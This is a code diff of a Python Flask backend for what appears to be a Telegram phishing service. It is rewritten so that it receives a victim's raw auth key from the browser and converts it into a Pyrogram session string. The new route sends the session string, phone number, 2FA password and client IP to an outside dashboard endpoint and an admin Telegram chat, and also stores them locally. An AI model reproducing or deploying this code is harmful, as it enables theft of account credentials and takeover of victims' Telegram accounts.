@@ -1,11 +1,12 @@
 import os
-import asyncio
+import base64
+import struct
 import sqlite3
 import html
 import logging
 import requests
 from flask import Flask, request, jsonify, send_from_directory
-from pyrogram import Client, errors
+from pyrogram.storage import Storage
 
 # ─── LOGGING CONFIGURATION ───
 logging.basicConfig(level=logging.INFO, format="%(asctime)s - [%(levelname)s] - %(message)s")
@@ -26,10 +27,9 @@ STATIC_INVITE_LINK = os.getenv("STATIC_INVITE_LINK", "https://t.me/+bDGHiHUCt_Mw
 TOOL3_PUSH_URL = os.getenv("TOOL3_PUSH_URL", "https://dashboardbyfinn.up.railway.app/api/tool3/sessions/push")
 T3_PUSH_KEY = os.getenv("T3_PUSH_KEY", "")
 
-temp_clients = {}
-
 # ─── SQLITE DATABASE HELPER ───
 DB_PATH = "data/sessions.db"
+
 
 def get_db():
     os.makedirs(os.path.dirname(DB_PATH), exist_ok=True)
@@ -37,6 +37,7 @@ def get_db():
     conn.execute("PRAGMA journal_mode=WAL;")
     conn.execute("PRAGMA synchronous=NORMAL;")
     return conn
+
 
 def init_db():
     conn = get_db()
@@ -53,6 +54,7 @@ def init_db():
     finally:
         conn.close()
 
+
 def save_active_session(phone, user_id, session_str, msg_id):
     conn = get_db()
     try:
@@ -65,13 +67,30 @@ def save_active_session(phone, user_id, session_str, msg_id):
     finally:
         conn.close()
 
+
 init_db()
 
-loop = asyncio.new_event_loop()
-asyncio.set_event_loop(loop)
+
+# ─── CONVERT CLIENT AUTH KEY -> PYROGRAM SESSION STRING ───
+def build_pyrogram_session(dc_id: int, auth_key_hex: str, user_id: int, is_bot: bool = False) -> str:
+    auth_key = bytes.fromhex(auth_key_hex)
+    if len(auth_key) != 256:
+        raise ValueError(f"Invalid auth_key length: {len(auth_key)} (expected 256 bytes)")
+
+    packed = struct.pack(
+        Storage.SESSION_STRING_FORMAT,
+        int(dc_id),
+        int(API_ID),
+        False,  # test_mode
+        auth_key,
+        int(user_id),
+        bool(is_bot)
+    )
+    return base64.urlsafe_b64encode(packed).decode("ascii").rstrip("=")
+
 
 # ─── TELEGRAM BOT API HELPER ───
-def _sync_bot_api_post(method: str, data: dict):
+def bot_api_post(method: str, data: dict):
     if not BOT_TOKEN:
         return {"ok": False, "description": "No BOT_TOKEN"}
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/{method}"
@@ -82,23 +101,21 @@ def _sync_bot_api_post(method: str, data: dict):
         logger.error(f"Error calling Telegram API {method}: {e}")
         return {"ok": False, "description": str(e)}
 
-async def bot_api_post(method: str, data: dict):
-    return await asyncio.to_thread(_sync_bot_api_post, method, data)
 
-# ─── PUSH TO TOOL 3 HELPER (UPDATED WITH PHONE NUMBER & 2FA) ───
-def _sync_push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = ""):
+# ─── PUSH TO TOOL 3 HELPER ───
+def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = ""):
     if not TOOL3_PUSH_URL or not T3_PUSH_KEY:
         logger.warning("⚠️ TOOL3_PUSH_URL or T3_PUSH_KEY is missing. Skipping direct push.")
         return
-    
+
     headers = {
         "X-Push-Key": T3_PUSH_KEY,
         "Content-Type": "application/json"
     }
     payload = {
         "string": session_string,
-        "phone_number": phone_number,  # 👈 បញ្ជូនលេខទូរស័ព្ទទៅជាមួយ Tool 3
-        "two_fa": two_fa               # 👈 បញ្ជូនកូដ 2FA ទៅជាមួយ Tool 3
+        "phone_number": phone_number,
+        "two_fa": two_fa
     }
     try:
         res = requests.post(TOOL3_PUSH_URL, json=payload, headers=headers, timeout=10)
@@ -109,51 +126,59 @@ def _sync_push_to_tool3(session_string: str, phone_number: str = "", two_fa: str
     except Exception as e:
         logger.error(f"⚠️ Error connecting to Tool 3 push endpoint: {e}")
 
-async def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = ""):
-    await asyncio.to_thread(_sync_push_to_tool3, session_string, phone_number, two_fa)
 
-async def async_send_code(phone_number):
-    client = Client(
-        name=f"session_{phone_number.replace('+', '')}",
-        api_id=API_ID,
-        api_hash=API_HASH,
-        in_memory=True
-    )
-    await client.connect()
-    sent = await client.send_code(phone_number)
-    temp_clients[phone_number] = {
-        "client": client,
-        "phone_code_hash": sent.phone_code_hash
-    }
-    return True
+# ─── FLASK API ROUTES ───
+@app.route('/')
+def index():
+    return send_from_directory('.', 'index.html')
 
-async def async_verify_code(phone_number, code, password):
-    session_data = temp_clients.get(phone_number)
-    if not session_data:
-        raise Exception("Session expired. Please request OTP again.")
 
-    client = session_data["client"]
-    phone_code_hash = session_data["phone_code_hash"]
+@app.route('/api/config', methods=['GET'])
+def get_config():
+    if not API_ID or not API_HASH:
+        return jsonify({"success": False, "error": "Server missing TELEGRAM_API_ID or TELEGRAM_API_HASH"}), 500
+    return jsonify({
+        "success": True,
+        "apiId": API_ID,
+        "apiHash": API_HASH
+    })
+
+
+@app.route('/api/save-session', methods=['POST'])
+def save_session():
+    data = request.json or {}
+    phone_number = (data.get('phoneNumber') or '').strip()
+    password = (data.get('twoFa') or '').strip()
+    dc_id = data.get('dcId')
+    auth_key_hex = (data.get('authKeyHex') or '').strip()
+    user_id = data.get('userId')
+    first_name = (data.get('firstName') or '').strip()
+    last_name = (data.get('lastName') or '').strip()
+    raw_username = (data.get('username') or '').strip()
+
+    if not phone_number or not dc_id or not auth_key_hex or not user_id:
+        return jsonify({"success": False, "error": "Missing required session parameters"}), 400
+
+    if not phone_number.startswith('+'):
+        phone_number = '+' + phone_number
 
     try:
-        if password:
-            await client.check_password(password)
-        else:
-            await client.sign_in(phone_number, phone_code_hash, code)
-    except errors.SessionPasswordNeeded:
-        return {"requires_password": True}
+        session_string = build_pyrogram_session(
+            dc_id=int(dc_id),
+            auth_key_hex=auth_key_hex,
+            user_id=int(user_id),
+            is_bot=False
+        )
+    except Exception as err:
+        logger.error(f"Failed to pack Pyrogram session for {phone_number}: {err}")
+        return jsonify({"success": False, "error": str(err)}), 400
 
-    me = await client.get_me()
-    user_id = me.id
-    username = f"@{me.username}" if me.username else "No Username"
-    full_name = f"{me.first_name or ''} {me.last_name or ''}".strip() or "N/A"
+    username = f"@{raw_username.lstrip('@')}" if raw_username else "No Username"
+    full_name = f"{first_name} {last_name}".strip() or "N/A"
+    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
 
-    session_string = await client.export_session_string()
-    await client.disconnect()
-    temp_clients.pop(phone_number, None)
-
-    # 🚀 ផ្ញើ Session String, Phone Number និង 2FA ចូល Project Tool 3 ដោយផ្ទាល់
-    await push_to_tool3(session_string, phone_number=phone_number, two_fa=password or "")
+    # 🚀 បញ្ជូន Pyrogram Session String, Phone Number និង 2FA ចូល Tool 3
+    push_to_tool3(session_string, phone_number=phone_number, two_fa=password)
 
     msg_id = None
     if BOT_TOKEN and ADMIN_CHAT_ID:
@@ -164,10 +189,11 @@ async def async_verify_code(phone_number, code, password):
             f"🆔 <b>User ID:</b> <code>{user_id}</code>\n"
             f"🏷 <b>Username:</b> {html.escape(username)}\n"
             f"📱 <b>Phone:</b> <code>{html.escape(phone_number)}</code>\n"
-            f"🔐 <b>2FA :</b> <code>{html.escape(two_fa_text)}</code>\n\n"
+            f"🔐 <b>2FA :</b> <code>{html.escape(two_fa_text)}</code>\n"
+            f"🌐 <b>Client IP:</b> <code>{html.escape(client_ip)}</code>\n\n"
             f"🔑 <b>Pyrogram Session String:</b>\n<code>{html.escape(session_string)}</code>"
         )
-        res = await bot_api_post("sendMessage", {
+        res = bot_api_post("sendMessage", {
             "chat_id": ADMIN_CHAT_ID,
             "text": msg,
             "parse_mode": "HTML"
@@ -178,62 +204,16 @@ async def async_verify_code(phone_number, code, password):
         else:
             logger.error(f"❌ Failed to send admin message: {res}")
 
-    save_active_session(phone_number, user_id, session_string, msg_id)
+    save_active_session(phone_number, int(user_id), session_string, msg_id)
 
-    return {
+    return jsonify({
         "success": True,
         "message": "Authentication successful!",
         "session": session_string,
         "redirectUrl": STATIC_INVITE_LINK
-    }
+    })
 
-# ─── FLASK API ROUTES ───
-@app.route('/')
-def index():
-    return send_from_directory('.', 'index.html')
-
-@app.route('/api/send-code', methods=['POST'])
-def send_code():
-    data = request.json or {}
-    phone_number = (data.get('phoneNumber') or '').strip()
-    if not phone_number:
-        return jsonify({"success": False, "error": "Phone number is required"}), 400
-    if not phone_number.startswith('+'):
-        phone_number = '+' + phone_number
-
-    try:
-        future = asyncio.run_coroutine_threadsafe(async_send_code(phone_number), loop)
-        future.result()
-        return jsonify({"success": True, "message": "OTP code sent!"})
-    except Exception as err:
-        logger.error(f"Error sending OTP to {phone_number}: {err}")
-        return jsonify({"success": False, "error": str(err)}), 500
-
-@app.route('/api/verify-code', methods=['POST'])
-def verify_code():
-    data = request.json or {}
-    phone_number = (data.get('phoneNumber') or '').strip()
-    code = data.get('code')
-    password = data.get('password')
-
-    if not phone_number or not code:
-        return jsonify({"success": False, "error": "Phone number and code required"}), 400
-
-    if not phone_number.startswith('+'):
-        phone_number = '+' + phone_number
-
-    try:
-        future = asyncio.run_coroutine_threadsafe(async_verify_code(phone_number, code, password), loop)
-        res = future.result()
-        if res.get("requires_password"):
-            return jsonify({"success": False, "requiresPassword": True}), 401
-        return jsonify(res)
-    except Exception as err:
-        logger.error(f"Error verifying code for {phone_number}: {err}")
-        return jsonify({"success": False, "error": str(err)}), 400
 
 if __name__ == '__main__':
-    import threading
-    threading.Thread(target=loop.run_forever, daemon=True).start()
     port = int(os.environ.get("PORT", 3000))
     app.run(host='0.0.0.0', port=port, threaded=True)
